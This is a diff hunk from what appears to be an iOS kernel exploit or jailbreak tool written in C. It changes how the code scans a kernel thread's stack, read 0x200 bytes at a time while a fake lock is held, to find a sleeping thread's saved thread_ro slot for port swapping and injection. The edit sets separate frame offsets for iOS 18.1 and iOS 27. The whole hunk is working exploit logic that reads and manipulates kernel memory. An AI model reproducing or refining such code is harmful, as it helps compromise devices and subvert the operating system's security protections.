@@ -293,15 +293,15 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     }
     // The frame of the sleeping call lies near the top of the 16 KB stack: read downwards from there, 0x200 bytes at a
     // time, and look after every step (the fake lock is held meanwhile - every read saved shortens that).
-    // The frame: the dummy's thread_ro, the mask two words on, the dummy thread and the helper thread at +7 and +8.
-    // On most kernels the helper thread also stands three words before it; 27.0.1 on A16 keeps something else there,
-    // so that word decides only when the four others match in more than one place.
+    // The frame contains the dummy's thread_ro, mask, dummy thread and helper thread at +7 and +8.
+    // iOS 18.1 places the mask at +3 and the helper thread at -4; iOS 27 uses +2 and usually -3.
+    int mask_word = g_lara_ios18_1 ? 3 : 2, helper_word = g_lara_ios18_1 ? -4 : -3;
     int lowest = 0x4000;
     for (int at = 0x4000 - 0x200; !e && at >= 0 && !slot; at -= 0x200) { if (kr(ks + at, pg + at, 0x200)) break; lowest = at;
-        for (int o = lowest + 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
-            if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + o; } }
+        for (int o = lowest + (helper_word == -4 ? 0x20 : 0x18); o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
+            if (q[0] == D_tro && q[mask_word] == mask && q[7] == g_D && q[8] == H && q[helper_word] == H) slot = ks + o; } }
     if (!e && !slot && lowest == 0) { int n = 0; uint64_t only = 0;
-        for (int o = 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H) { n++; only = ks + o; } }
+        for (int o = 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o); if (q[0] == D_tro && q[mask_word] == mask && q[7] == g_D && q[8] == H) { n++; only = ks + o; } }
         if (n == 1) { slot = only; L(@"[INJ] saved thread_ro found by four of its five neighbours (stack +0x%llx)", only - ks); } }
     if (!e && !slot) {      // diagnostic: every place on the stack that holds the dummy's thread_ro, with its neighbours
         for (int o = lowest + 0x50; o + 0x68 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o); if (q[0] != D_tro) continue;
